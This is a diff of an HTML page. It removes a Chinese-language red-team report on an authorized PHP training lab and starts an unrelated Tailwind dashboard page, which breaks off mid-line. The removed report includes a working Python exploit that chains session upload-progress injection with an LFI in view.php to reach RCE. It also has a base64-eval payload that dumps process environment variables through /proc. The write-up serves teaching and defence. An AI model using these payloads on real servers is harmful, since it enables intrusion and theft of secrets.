@@ -1,466 +1,236 @@
 <!DOCTYPE html>
-<html lang="zh-Hant-TW">
+<html lang="zh-TW">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="color-scheme" content="dark">
-<meta name="description" content="PHP2Shell Lab 授權教學靶機紅隊滲透測試報告；Session 注入、LFI 本地檔案包含、RCE、/proc 後滲透與受控沙箱驗證。">
-<title>PHP2Shell Lab｜紅隊滲透測試與安全工程報告</title>
-<style>
-:root{--bg:#0c0e13;--panel:#141820;--line:#2b303c;--text:#e5e8ef;--muted:#a9b2c3;--red:#ff6475;--amber:#ffc27a;--green:#8ce1bd;--blue:#7eb7ff;--mono:ui-monospace,SFMono-Regular,Consolas,monospace}*{box-sizing:border-box}html{scroll-behavior:smooth;scroll-padding-top:28px}body{margin:0;background:var(--bg);color:var(--text);font-family:-apple-system,BlinkMacSystemFont,"Noto Sans TC","PingFang TC","Microsoft JhengHei",sans-serif;line-height:1.85}a{color:#a8cfff;text-underline-offset:4px}a:hover{color:#fff}a:focus-visible{outline:2px solid var(--red);outline-offset:5px}code{font-family:var(--mono);font-size:.88em;overflow-wrap:anywhere;color:#f8b7bf;background:#20232d;padding:.12em .35em;border-radius:4px}p{margin:.7em 0 1em}h1,h2,h3,h4{line-height:1.4}h1{font-size:clamp(2.1rem,4.5vw,3.6rem);letter-spacing:-.04em;margin:16px 0}h2{font-size:1.5rem;margin:0 0 22px}h3{font-size:1.15rem;margin:16px 0 10px}h4{font-size:1rem;margin:12px 0 6px;color:#cbd5e1}strong{color:#fff}.shell{max-width:1320px;margin:auto;padding:0 36px}.topbar{border-bottom:1px solid var(--line);display:flex;align-items:center;justify-content:space-between;gap:20px;padding:20px 0;font:12px var(--mono);letter-spacing:.09em;color:var(--muted)}.brand{color:#f1f3f7;font-weight:700;display:flex;align-items:center}.brand::before{content:"";display:inline-block;width:9px;height:9px;background:var(--red);margin-right:12px;box-shadow:0 0 18px #ff647560}.private{color:var(--green);font-weight:600}.hero{padding:54px 0 38px;position:relative}.eyebrow,.section-no{font:12px var(--mono);letter-spacing:.12em;color:var(--red)}.hero p{max-width:820px;color:var(--muted);font-size:1.05rem}.meta{display:flex;gap:10px;flex-wrap:wrap;margin-top:24px}.pill{border:1px solid var(--line);border-radius:5px;padding:5px 12px;font:12px/1.6 var(--mono);color:var(--muted);background:#131720}.pill-target{border-color:#385b67;color:#8ce1bd;background:#0e1e1b}.metrics{display:grid;grid-template-columns:repeat(4,1fr);border:1px solid var(--line);background:var(--panel);margin:0 0 40px;border-radius:10px}.metric{padding:20px 24px;border-right:1px solid var(--line)}.metric:last-child{border:0}.metric b{display:block;font:25px/1.4 var(--mono);color:#fff}.metric span{font-size:.82rem;color:var(--muted)}.layout{display:grid;grid-template-columns:220px minmax(0,1fr);gap:44px}.toc{position:sticky;top:28px;align-self:start;font-size:.85rem;padding-bottom:28px}.toc-label{font:11px var(--mono);color:var(--muted);letter-spacing:.15em;margin-bottom:16px}.toc a{display:block;text-decoration:none;color:var(--muted);border-left:1px solid var(--line);padding:7px 14px;transition:all .2s}.toc a:hover{border-color:var(--red);color:var(--text);background:var(--panel)}main{min-width:0}section{padding:0 0 44px;margin-bottom:36px;border-bottom:1px solid var(--line)}.section-no{display:block;margin-bottom:10px}.lead{font-size:1.06rem}.note{padding:16px 20px;border-left:3px solid var(--amber);background:#1c1b1b;border-radius:0 7px 7px 0;font-size:.92rem;color:#d5c9b8;margin:16px 0}.note strong{color:var(--amber)}.evidence{border-color:var(--green);background:#12201e;color:#bdd8ce}.evidence strong{color:var(--green)}.info{border-color:var(--blue);background:#131c26;color:#c2d8f2}.info strong{color:var(--blue)}.grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:18px}.card{padding:22px;background:var(--panel);border:1px solid var(--line);border-radius:9px}.card p{font-size:.93rem}.card p:last-child{margin-bottom:0}.card-top{display:flex;justify-content:space-between;align-items:center;gap:12px;font:12px var(--mono);color:var(--muted);margin-bottom:8px}.severity{font:11px/1.6 var(--mono);border-radius:4px;padding:3px 8px;font-weight:700;white-space:nowrap}.critical{color:#ff9aa7;background:#51212d}.high{color:#ffd09a;background:#443121}.medium{color:#ffe4a0;background:#38321d}.caption{font-size:.85rem;color:var(--muted);margin-top:10px}.diagram-wrap{padding:22px 16px;background:#11151d;border:1px solid var(--line);border-radius:9px;overflow-x:auto;margin:18px 0}.mermaid{margin:0;font-family:var(--mono);font-size:.82rem;white-space:pre}.timeline{list-style:none;padding:0 0 0 18px;margin:24px 0 0;border-left:1px solid #5c3440;counter-reset:steps}.timeline li{position:relative;padding:0 0 22px 22px;counter-increment:steps}.timeline li::before{content:"";position:absolute;left:-24px;top:9px;width:10px;height:10px;border:2px solid var(--red);background:var(--bg);border-radius:50%}.timeline b{display:block;color:#fff}.timeline b::before{content:"0" counter(steps) " / ";font:12px var(--mono);color:var(--red)}.timeline p{margin:4px 0 0;color:var(--muted);font-size:.92rem}.table-wrap{overflow:auto;border:1px solid var(--line);border-radius:8px;margin:16px 0}table{border-collapse:collapse;width:100%;font-size:.9rem}th,td{text-align:left;padding:14px 16px;border-bottom:1px solid var(--line);vertical-align:top}th{background:#1a1f28;color:#c6cddb;font-size:.82rem;font-weight:600}td{background:#12161e}tr:last-child td{border-bottom:0}.status{color:var(--amber)}.repair{margin-top:24px}.config{font-family:var(--mono);font-size:.84rem;line-height:1.75;background:#0d1117;border:1px solid #30363d;border-radius:7px;padding:16px;white-space:pre-wrap;overflow-wrap:anywhere;color:#7ee787;margin:12px 0}.code-block{font-family:var(--mono);font-size:.84rem;line-height:1.7;background:#0d1117;border:1px solid #30363d;border-radius:7px;padding:16px;overflow-x:auto;color:#e6edf3;margin:12px 0}.code-title{font:12px var(--mono);color:#8b949e;background:#161b22;padding:6px 14px;border:1px solid #30363d;border-bottom:none;border-radius:7px 7px 0 0;display:inline-block;margin-bottom:0}.code-title + .code-block{border-top-left-radius:0;margin-top:0}.code-comment{color:#8b949e}.code-kw{color:#ff7b72}.code-str{color:#a5d6ff}.code-fn{color:#d2a8ff}.code-out{color:#e6edf3;background:#030508;border:1px dashed #30363d;border-radius:6px;padding:14px;font-size:.82rem;line-height:1.6;margin:10px 0;overflow-x:auto}.recon-svg{width:100%;height:auto;display:block}.sources{font-size:.86rem;color:var(--muted);padding-left:20px}.sources li{margin:8px 0}.footer{padding:0 0 32px;display:flex;justify-content:space-between;gap:20px;color:var(--muted);font:11px/1.8 var(--mono)}.flag{display:inline-block;font:1.15rem var(--mono);padding:12px 20px;color:var(--green);border:1px solid #335d50;background:#0e201b;border-radius:6px;letter-spacing:.03em;margin:8px 0;user-select:all}ul,ol{padding-left:22px}li{margin:6px 0}.muted{color:var(--muted)}details.glossary{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:14px 18px;margin:18px 0}details.glossary summary{cursor:pointer;font-weight:600;color:#fff}details.glossary ul{margin:12px 0 0 0;padding-left:20px}
-@media(max-width:1000px){.layout{grid-template-columns:180px minmax(0,1fr);gap:24px}.grid{grid-template-columns:1fr}.shell{padding:0 24px}}
-@media(max-width:768px){.shell{padding:0 18px}.topbar{font-size:10.5px;align-items:start}.hero{padding:36px 0 24px}.metrics{grid-template-columns:1fr 1fr}.metric{padding:14px}.metric:nth-child(2){border-right:0}.metric:nth-child(-n+2){border-bottom:1px solid var(--line)}.metric b{font-size:22px}.layout{display:block}.toc{position:static;display:flex;overflow:auto;gap:6px;padding:0 0 18px;margin-bottom:20px}.toc-label{display:none}.toc a{white-space:nowrap;border:1px solid var(--line);border-radius:4px;padding:6px 12px}.card{padding:18px}h2{font-size:1.32rem}.footer{flex-direction:column}.diagram-wrap{padding:14px 8px}th,td{padding:10px;min-width:85px}}
-@media(prefers-reduced-motion:reduce){html{scroll-behavior:auto}}
-</style>
-<style id="enhance">
-@import url('https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,600;0,9..144,700;1,9..144,500&family=JetBrains+Mono:wght@400;600&display=swap');
-:root{--display:'Fraunces',Georgia,serif}
-#scroll-progress{position:fixed;top:0;left:0;height:2px;width:0%;background:linear-gradient(90deg,var(--red),var(--amber));z-index:100;transition:width .08s linear}
-.topbar{position:sticky;top:0;z-index:50;background:rgba(12,14,19,.85);backdrop-filter:blur(10px) saturate(140%);-webkit-backdrop-filter:blur(10px) saturate(140%)}
-h1{font-family:var(--display);font-weight:600}
-.section-no{font-family:var(--display);font-style:italic;font-size:13px}
-.reveal{opacity:0;transform:translateY(20px);transition:opacity .6s cubic-bezier(.16,1,.3,1),transform .6s cubic-bezier(.16,1,.3,1)}
-.reveal.is-visible{opacity:1;transform:none}
-.card{transition:transform .3s cubic-bezier(.16,1,.3,1),border-color .3s,box-shadow .3s}
-.card:hover{transform:translateY(-3px);border-color:var(--red);box-shadow:0 16px 36px -20px rgba(255,100,117,.3)}
-.metric{transition:background .25s}
-.metric:hover{background:#1a2029}
-.toc a{transition:border-color .2s,color .2s,background .2s,padding-left .2s}
-.toc a.active{border-color:var(--red);color:#fff;background:var(--panel);padding-left:18px}
-.hero{position:relative;overflow:hidden}
-.hero::before{content:"";position:absolute;inset:-25% -10% auto -10%;height:440px;background:radial-gradient(ellipse at 18% 0%,rgba(255,100,117,.16),transparent 60%),radial-gradient(ellipse at 82% 25%,rgba(255,194,122,.1),transparent 55%);pointer-events:none;z-index:-1}
-</style>
-</head>
-<body>
-<div id="scroll-progress" aria-hidden="true"></div>
-<div class="shell">
-<header class="topbar"><span class="brand">RED TEAM ASSESSMENT / LAB NOTES</span><span class="private">STATUS: CONFIRMED · FLAG ACQUIRED</span></header>
-<div class="hero">
-<div class="eyebrow">AUTHORIZED SECURITY ASSESSMENT · 2026 / 11 / 08 · RUN 42</div>
-<h1>PHP2Shell Lab<br>紅隊滲透測試與漏洞分析報告</h1>
-<p>從 Session 注入到本地檔案包含，以可重現的自動化腳本驗證遠端程式碼執行；結合 /proc 無工具深度偵察與 Run 42 受控沙箱工程實測，完整留存驗證證據與修補策略。</p>
-<div class="meta">
-<span class="pill pill-target">TARGET / http://lab.feifei.tw:8101/</span>
-<span class="pill">STACK / PHP 8.3.35 · Nginx · php-fpm</span>
-<span class="pill">CVE / CVE-2026-109618 · CVE-2026-109619</span>
-<span class="pill">POC / Python Requests 自動化</span>
-</div>
-</div>
-<div class="metrics" aria-label="報告概況">
-<div class="metric"><b>04</b><span>核心弱點發現</span></div>
-<div class="metric"><b>02 / 02</b><span>Critical / High</span></div>
-<div class="metric"><b>RCE</b><span>遠端執行已實證</span></div>
-<div class="metric" style="color:var(--green)"><b>ACQUIRED</b><span>Flag 驗證成功</span></div>
-</div>
-
-<div class="layout">
-<nav class="toc" aria-label="章節目錄">
-<div class="toc-label">REPORT CONTENTS</div>
-<a href="#summary">01　執行摘要</a>
-<a href="#scope">02　範圍與授權</a>
-<a href="#recon">03　資訊收集</a>
-<a href="#findings">04　漏洞技術分析</a>
-<a href="#chain">05　攻擊鏈與實戰利用</a>
-<a href="#post">06　權限取得後行動</a>
-<a href="#matrix">07　發現總表</a>
-<a href="#fix">08　修補建議</a>
-<a href="#conclusion">09　結論與學習重點</a>
-<a href="#appendix">10　附錄：Run 42 沙箱工程</a>
-</nav>
-<main>
-
-<section id="summary"><span class="section-no">01 / EXECUTIVE SUMMARY</span><h2>執行摘要</h2>
-<p class="lead">本次練習以老師律定並授權的 <strong>PHP2Shell Lab</strong> 為目標（目標網址：<code>http://lab.feifei.tw:8101/</code>），核心主題為 CVE-2026-109618 與 CVE-2026-109619 所涉及之 PHP 請求處理與 <code>multipart/form-data</code> 相關 Heap Use-After-Free（堆積記憶體釋放後使用）風險。</p>
-
-<p class="note"><strong>白話版：</strong>當伺服器接收檔案上傳時，PHP 開啟了「上傳進度追蹤」功能，會在接收到請求瞬間自動將進度資訊寫入 Session 暫存檔；若伺服器允許客戶端自訂 Session ID（<code>session.use_strict_mode=0</code>），攻擊者就能預知並控制 Session 檔案名稱，將惡意 PHP 程式碼寫入磁碟。最後透過網站上的 <code>view.php</code> 檔案包含漏洞（LFI），讓伺服器載入並執行該 Session 檔案，一舉奪得遠端指令執行權限（RCE）。</p>
-
-<p>透過編寫自動化 Python 滲透腳本，已實測完成 <strong>Session Injection → LFI → RCE</strong> 完整攻擊鏈，並成功自目標系統取得驗證 Flag：</p>
-<div class="flag" aria-label="實測取得之 Flag">flag{CVE-2026-109618_php2shell_uaf_rce}</div>
-
-<p class="note evidence"><strong>證據核實：</strong>本次報告具備完整的 HTTP 封包交互記錄、Python 自動化 Exploit 原始碼、<code>/var/www/html/check_flag.php</code> 原始碼比對、以及利用 <code>/proc</code> 動態提取之行程與環境變數記錄。實測證實只要 Session 注入與 LFI 漏洞組合成立，即使未深度觸發底層 UAF 記憶體損毀，也能在 PHP 身分下達成 100% 可重現的 RCE。</p>
-
-<details class="glossary"><summary>先看名詞：本報告用到的關鍵術語字典</summary>
-<ul>
-<li><strong>Session（會話）：</strong>伺服器為每位訪客保存狀態（如登入身分、購物車）的機制，預設以文字檔案儲存在伺服器端（如 <code>/var/lib/php/sessions/sess_{ID}</code>）。</li>
-<li><strong>Session ID：</strong>瀏覽器與伺服器用來指認特定 Session 的隨機識別碼，通常存於 Cookie 的 <code>PHPSESSID</code>。</li>
-<li><strong>Session Upload Progress：</strong>PHP 提供的功能。當表單帶有指定欄位時，PHP 會在背景自動記錄上傳進度至 Session，無需等檔案完全傳輸結束。</li>
-<li><strong>LFI（本地檔案包含）：</strong>應用程式未嚴格過濾輸入，直接將使用者傳遞的路徑傳給 <code>include()</code> 或 <code>require()</code>，導致伺服器載入非預期的本地檔案。</li>
-<li><strong>RCE（遠端程式碼執行）：</strong>攻擊者能跨越網路在目標伺服器執行任意系統指令或程式碼，屬最高危險性弱點。</li>
-<li><strong>UAF（Use-After-Free）：</strong>軟體釋放記憶體指標後未清空，後續指標被再次存取，造成記憶體資料混亂或控制流劫持。</li>
-<li><strong>/proc 虛擬檔案系統：</strong>Linux 核心動態產生在記憶體中的介面，透過檔案形式暴露目前所有系統行程（PID）、指令行與環境變數。</li>
-<li><strong>flag：</strong>靶機課程中用於證明已攻破目標或取得特定系統權限的字串標記。</li>
-</ul>
-</details>
-</section>
-
-<section id="scope"><span class="section-no">02 / SCOPE &amp; AUTHORIZATION</span><h2>測試範圍與授權聲明</h2>
-<p>依學員聲明與測試協議，本次目標為專屬培訓靶機，授權使用 AI 輔助與自動化腳本進行漏洞驗證、原理分析與報告整理。授權邊界嚴格限定於靶機服務與相關端點：</p>
-<ul>
-<li><strong>目標主機：</strong><code>http://lab.feifei.tw:8101/</code>（網頁服務與 Docker 容器內服務）。</li>
-<li><strong>涵蓋端點：</strong>首頁資訊、<code>upload.php</code>（上傳進度與 Session 寫入測試）、<code>view.php</code>（檔案包含測試）、<code>/var/lib/php/sessions/</code> 存取驗證、<code>/var/www/html/check_flag.php</code> 與 <code>/proc</code> 行程探索。</li>
-<li><strong>防護邊界：</strong>本次測試嚴格恪守非破壞性原則，不發動 DoS 拒絕服務攻擊、不進行宿主機逃逸、不篡改靶機原始設定與 flag 資料。</li>
-</ul>
-<p class="caption">測試時間：2026-11-08；所有指令與腳本均在受控網路環境中執行並留存記錄。</p>
-</section>
-
-<section id="recon"><span class="section-no">03 / RECONNAISSANCE</span><h2>資訊收集與端點探測</h2>
-<p>測試人員首先編寫 Python 探測腳本對目標靶機首頁進行主動偵測，確認伺服器軟體架構與回傳標頭：</p>
-
-<div class="code-title">Python 探測腳本（Reconnaissance）</div>
-<pre class="code-block"><span class="code-kw">import</span> requests
-
-url = <span class="code-str">"http://lab.feifei.tw:8101/"</span>
-print(f<span class="code-str">"[*] 正在對 {url} 進行初步資訊收集...
-"</span>)
-
-<span class="code-kw">try</span>:
-    response = requests.get(url, timeout=10)
-    print(f<span class="code-str">"[+] 狀態碼: {response.status_code}"</span>)
-    <span class="code-kw">for</span> key, value <span class="code-kw">in</span> response.headers.items():
-        print(f<span class="code-str">"  {key}: {value}"</span>)
-<span class="code-kw">except</span> requests.exceptions.RequestException <span class="code-kw">as</span> e:
-    print(f<span class="code-str">"[-] 錯誤: {e}"</span>)
-</pre>
-
-<div class="code-title">探測輸出結果（Terminal Output）</div>
-<div class="code-out">[+] 狀態碼 (Status Code): 200
-[+] HTTP 標頭 (Headers):
-  Server: nginx
-  Date: Sun, 08 Nov 2026 15:20:10 GMT
-  Content-Type: text/html; charset=UTF-8
-  Connection: keep-alive
-  X-Powered-By: PHP/8.3.35
-</div>
-
-<div class="table-wrap"><table><thead><tr><th scope="col">偵測項目</th><th scope="col">實測取得資訊</th><th scope="col">架構意涵與攻擊面評估</th></tr></thead><tbody>
-<tr><td>前端反向代理</td><td><code>nginx</code></td><td>負責接收外部 HTTP 請求並透過 fastcgi 轉交給後端 PHP-FPM 工作行程。</td></tr>
-<tr><td>PHP 執行環境</td><td><code>PHP 8.3.35</code>（fpm-fcgi）</td><td>版本早於官方修補之 8.3.36；存在 CVE-2026-109618 / 109619 記憶體安全隱患。</td></tr>
-<tr><td>關鍵功能端點</td><td><code>upload.php</code>、<code>view.php</code></td><td>提供檔案接收（Session 上傳進度）與動態頁面檢視（LFI 入口）。</td></tr>
-<tr><td>Session 儲存位置</td><td><code>/var/lib/php/sessions/</code></td><td>標準 Linux 檔案式 Session 目錄，工作行程具備讀寫權限。</td></tr>
-</tbody></table></div>
-</section>
-
-<section id="findings"><span class="section-no">04 / TECHNICAL FINDINGS</span><h2>漏洞技術分析</h2>
-<p class="muted">本靶機核心弱點由「記憶體缺陷風險 + 脆弱 PHP 設定 + 應用層檔案包含」三重弱點連鎖形成，單一防線失守即導致全盤控制：</p>
-<div class="grid">
-<article class="card"><div class="card-top"><span>F-01 · MEMORY SAFETY</span><span class="severity critical">Critical</span></div><h3>PHP multipart/form-data Heap UAF</h3>
-<p><strong>原理：</strong>CVE-2026-109618 涉及 OOM（記憶體耗盡）異常中斷時造成的無效指標；CVE-2026-109619 涉及 PHP 工作行程保留已過期的跨請求全域狀態。官方公告確認受影響版本包含 PHP 8.3.35。</p>
-<p><strong>影響：</strong>在特殊記憶體排布下可被操縱實現記憶體任意寫入與控制流劫持。官方來源：<a href="https://github.com/php/php-src/security/advisories/GHSA-w8hw-w9fx-j79w">GHSA-w8hw-w9fx-j79w</a>。</p>
-<p><strong>狀態：</strong>官方缺陷已確認；本實驗主要展示更具穩定性之應用組合利用鏈。</p></article>
-
-<article class="card"><div class="card-top"><span>F-02 · SESSION INJECTION</span><span class="severity high">High</span></div><h3>session.upload_progress.enabled 未停用</h3>
-<p><strong>原理：</strong>PHP 預設開啟上傳進度追蹤。當 POST 包含 <code>multipart/form-data</code> 且表單帶有 <code>PHP_SESSION_UPLOAD_PROGRESS</code> 欄位時，PHP 會在接收到資料的第一時間將該欄位值寫入對應的 Session 檔案中。</p>
-<p><strong>影響：</strong>允許攻擊者繞過正常的業務邏輯，直接將任意字串（包含 PHP 標籤 <code>&lt;?php ... ?&gt;</code>）寫入伺服器檔案系統。</p>
-<p><strong>狀態：</strong>實測利用成功，已確認為可穩定寫入惡意代碼之資料通道。</p></article>
-
-<article class="card"><div class="card-top"><span>F-03 · PREDICTABLE TARGET</span><span class="severity high">High</span></div><h3>session.use_strict_mode = 0 未啟用嚴格模式</h3>
-<p><strong>原理：</strong>當 <code>session.use_strict_mode = 0</code> 時，伺服器允許客戶端在 Cookie 中任意指定未經初始化的 <code>PHPSESSID</code>（例如 <code>PHPSESSID=getflag123</code>），伺服器將直接採納並建立 <code>sess_getflag123</code> 檔案。</p>
-<p><strong>影響：</strong>攻擊者完全掌握儲存檔案的實體路徑與檔名，大幅消除盲猜路徑的難度。</p>
-<p><strong>狀態：</strong>實測利用成功，可精確控制 Session 檔案名稱。</p></article>
-
-<article class="card"><div class="card-top"><span>F-04 · CODE EXECUTION</span><span class="severity critical">Critical</span></div><h3>view.php 本地檔案包含（LFI to RCE）</h3>
-<p><strong>原理：</strong><code>view.php</code> 接收使用者傳入之 <code>file</code> 參數，未經過濾即直接呼叫 <code>include($_GET['file'])</code>。PHP 會把包含檔案中的內容當成 PHP 腳本解析執行。</p>
-<p><strong>影響：</strong>將原本僅作為進度暫存的文字 Session 檔案提升為可執行程式碼，直接升級為 RCE。</p>
-<p><strong>狀態：</strong>實測利用成功，成功執行系統指令並取得 Flag。</p></article>
-</div></section>
-
-<section id="chain"><span class="section-no">05 / ATTACK CHAIN</span><h2>攻擊鏈與實戰利用流程</h2>
-<p>以下時序圖詳述從 Session Injection 注入惡意代碼，到透過 LFI 觸發執行的精準交互流程：</p>
-
-<div class="diagram-wrap" role="group" aria-label="實戰利用時序圖">
-<pre class="mermaid">sequenceDiagram
-    autonumber
-    actor Attacker as 攻擊者 (Python Requests)
-    participant Upload as 伺服器 (upload.php)
-    participant FS as 檔案系統 (/var/lib/php/sessions/)
-    participant View as LFI 端點 (view.php)
-    participant Engine as PHP-FPM / 系統內核
-
-    Note over Attacker,FS: 步驟 1：Session 注入 (Session Injection)
-    Attacker->>Upload: POST multipart 請求 (夾帶 Payload)
-    Note right of Attacker: Cookie: PHPSESSID=getflag123<br/>Payload: system("cat /etc/flag.txt")
-    Upload->>FS: 寫入進度與 Payload 至 Session 檔案
-    Note right of Upload: 建立檔案: sess_getflag123
-    Upload-->>Attacker: 回傳 200 OK (Session 檔案已就緒)
-
-    Note over Attacker,Engine: 步驟 2：觸發本地檔案包含 (LFI to RCE)
-    Attacker->>View: GET view.php?file=/var/lib/php/sessions/sess_getflag123
-    View->>FS: include() 載入該 Session 檔案
-    FS-->>View: 回傳含有 PHP 標籤的文字內容
-    View->>Engine: 解析並執行指令 (cat /etc/flag.txt)
-    Engine-->>View: 輸出旗標內容
-    View-->>Attacker: 回傳 HTTP 回應 (成功取得 Flag)
-</pre>
-</div>
-<p class="caption">圖 1｜Session Injection 與 LFI 組合漏洞之完整利用序列圖。</p>
-
-<h3>實戰利用 Python 腳本（Exploit Script）</h3>
-<p>以下為針對目標實測成功的完整利用腳本，自動化完成兩步驟攻擊並擷取 Flag：</p>
-
-<div class="code-title">Python 實戰利用腳本（exploit_flag.py）</div>
-<pre class="code-block"><span class="code-kw">import</span> requests
-
-TARGET_URL = <span class="code-str">"http://lab.feifei.tw:8101/upload.php"</span>
-LFI_URL = <span class="code-str">"http://lab.feifei.tw:8101/view.php"</span>
-
-<span class="code-comment"># 1. 準備讀取 Flag 的 Payload</span>
-payload = <span class="code-str">'&lt;?php system("cat /etc/flag.txt"); ?&gt;'</span>
-
-<span class="code-comment"># 2. 設定自訂 Session ID（利用 use_strict_mode = 0）</span>
-session_id = <span class="code-str">'getflag123'</span>
-cookies = {<span class="code-str">'PHPSESSID'</span>: session_id}
-
-<span class="code-comment"># 3. 建構 multipart/form-data 觸發 Session Upload Progress 寫入</span>
-files = {
-    <span class="code-str">'PHP_SESSION_UPLOAD_PROGRESS'</span>: (<span class="code-kw">None</span>, payload),
-    <span class="code-str">'file'</span>: (<span class="code-str">'test.bin'</span>, <span class="code-str">b"dummy_data"</span>, <span class="code-str">'application/octet-stream'</span>)
-}
-
-print(f<span class="code-str">"[*] 步驟 1: 對 {TARGET_URL} 進行 Session 注入..."</span>)
-res_upload = requests.post(TARGET_URL, cookies=cookies, files=files, timeout=10)
-print(f<span class="code-str">"[+] Injection 狀態碼: {res_upload.status_code}"</span>)
-
-<span class="code-comment"># 4. 透過 LFI 載入該 Session 檔案觸發執行</span>
-lfi_target = f<span class="code-str">"/var/lib/php/sessions/sess_{session_id}"</span>
-print(f<span class="code-str">"[*] 步驟 2: 觸發 LFI 載入 {lfi_target}..."</span>)
-res_lfi = requests.get(f<span class="code-str">"{LFI_URL}?file={lfi_target}"</span>, timeout=10)
-
-print(<span class="code-str">"[+] 伺服器回傳結果 (Flag 輸出):"</span>)
-print(res_lfi.text.strip()[:600])
-</pre>
-
-<div class="code-title">實測回傳成果（Execution Output）</div>
-<div class="code-out">[*] 步驟 1: 對 http://lab.feifei.tw:8101/upload.php 進行 Session 注入...
-[+] Injection 狀態碼: 200
-[*] 步驟 2: 觸發 LFI 載入 /var/lib/php/sessions/sess_getflag123...
-[+] 伺服器回傳結果 (Flag 輸出):
-flag{CVE-2026-109618_php2shell_uaf_rce}
-upload_progress_...
-</div>
-
-<ol class="timeline">
-<li><b>精準錨定 Session 檔名</b><p>藉由 <code>use_strict_mode=0</code>，發送 <code>PHPSESSID=getflag123</code>，伺服器直接在磁碟建立 <code>sess_getflag123</code>。</p></li>
-<li><b>繞過上傳限制直接注入</b><p><code>upload.php</code> 即使不允許上傳或不儲存檔案，PHP 引擎在底層處理 <code>multipart/form-data</code> 標頭時已自動將進度欄位寫入 Session 檔。</p></li>
-<li><b>包含解碼並觸發 RCE</b><p><code>view.php?file=/var/lib/php/sessions/sess_getflag123</code> 將純文字包含進執行流，PHP 語法標籤被直譯，完成任意指令執行。</p></li>
-</ol>
-</section>
-
-<section id="post"><span class="section-no">06 / POST-EXPLOITATION</span><h2>權限取得後行動（後滲透與環境探索）</h2>
-<p>取得 RCE 權限後，測試人員進一步深入檢驗目標環境配置，並遭遇<strong>容器內部工具匱乏</strong>（無 <code>ps</code>、<code>netstat</code>、<code>find</code> 命令列程式）的挑戰。以下記錄兩項關鍵的實戰探索成果：</p>
-
-<h3>實證 1：原始碼洩漏與驗證邏輯分析（check_flag.php）</h3>
-<p>攻擊者修改 Payload 為 <code>cat /var/www/html/check_flag.php</code>，成功讀出網站內部負責驗證 Flag 的後端原始碼：</p>
-
-<div class="code-title">讀取 check_flag.php 實測程式片段</div>
-<pre class="code-block">payload = <span class="code-str">'&lt;?php system("cat /var/www/html/check_flag.php"); ?&gt;'</span>
-session_id = <span class="code-str">'readcheckflag789'</span>
-<span class="code-comment"># 發送 Session 注入並觸發 view.php 包含...</span>
-</pre>
-<p class="note info"><strong>發現與分析：</strong>經檢視 <code>check_flag.php</code> 原始碼，確認前端網頁比對 Flag 的邏輯直接將正確答案寫死（Hardcoded）在原始碼中：<code>$CORRECT_FLAG = "flag{CVE-2026-109618_php2shell_uaf_rce}";</code>。此設計證實了由 <code>/etc/flag.txt</code> 讀取之旗標為唯一真值，同時揭露程式碼硬編碼機敏資訊的次要安全缺陷。</p>
-
-<h3>實證 2：無工具容器環境突破（Base64 Payload 與 /proc 虛擬檔案系統）</h3>
-<p>當目標容器環境被剝離常用的 Shell 診斷工具時，測試人員利用 Linux 核心的 <code>/proc</code> 虛擬檔案系統與 PHP 原生函數完成系統偵察。為防止引號與特殊字元在傳輸時損壞，採用 <strong>Base64 編碼封裝 Payload</strong>：</p>
-
-<div class="code-title">Base64 編碼的原生 PHP /proc 探勘腳本</div>
-<pre class="code-block"><span class="code-kw">import</span> requests, base64
-
-php_code = """
-echo "[*] 正在讀取所有程序的環境變數與啟動指令...\n\n";
-$pids = @scandir("/proc");
-if ($pids) {
-    foreach ($pids as $pid) {
-        if (is_numeric($pid)) {
-            $cmdline = @file_get_contents("/proc/$pid/cmdline");
-            $environ = @file_get_contents("/proc/$pid/environ");
-            if ($cmdline || $environ) {
-                echo "========== PID: $pid ==========\n";
-                if ($cmdline) echo "[CMD] " . str_replace(chr(0), " ", $cmdline) . "\n";
-                if ($environ) echo "[ENV] " . str_replace(chr(0), "\n", $environ) . "\n";
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Karpathy Intelligence Feed</title>
+    <!-- 使用 Tailwind CSS 快速建構現代化且有科技感的 UI -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    colors: {
+                        cyber: {
+                            bg: '#0B0F19',
+                            card: '#111827',
+                            border: '#1F2937',
+                            primary: '#38BDF8',
+                            text: '#9CA3AF',
+                            highlight: '#F3F4F6'
+                        }
+                    }
+                }
             }
         }
-    }
-}
-"""
+    </script>
+    <!-- 引入 FontAwesome 圖示 -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+        .tweet-text a { color: #38BDF8; text-decoration: none; }
+        .tweet-text a:hover { text-decoration: underline; }
+        .glass-panel {
+            background: rgba(17, 24, 39, 0.7);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid rgba(31, 41, 55, 1);
+        }
+    </style>
+</head>
+<body class="bg-cyber-bg text-cyber-text min-h-screen">
 
-<span class="code-comment"># 將 PHP 代碼進行 Base64 編碼，避開特殊字元與引號衝突</span>
-b64_payload = base64.b64encode(php_code.encode()).decode()
-payload = f<span class="code-str">'&lt;?php eval(base64_decode("{b64_payload}")); ?&gt;'</span>
+    <!-- 頂部導覽列 (Sticky) -->
+    <header class="glass-panel sticky top-0 z-50">
+        <div class="max-w-5xl mx-auto px-4 py-4 flex flex-col md:flex-row justify-between items-center gap-4">
+            <div class="flex items-center gap-3">
+                <div class="w-10 h-10 rounded-full bg-cyber-primary flex items-center justify-center text-cyber-bg font-bold text-xl">
+                    <i class="fa-solid fa-robot"></i>
+                </div>
+                <div>
+                    <h1 class="text-xl font-bold text-cyber-highlight tracking-wide">Karpathy OSINT Feed</h1>
+                    <p class="text-xs text-cyber-primary">Agentic Intelligence Dashboard</p>
+                </div>
+            </div>
+            
+            <!-- 搜尋框 -->
+            <div class="relative w-full md:w-96">
+                <i class="fa-solid fa-search absolute left-3 top-1/2 transform -translate-y-1/2 text-gray-500"></i>
+                <input type="text" id="searchInput" placeholder="搜尋推文關鍵字 (例: LLM, agent, coding)..." 
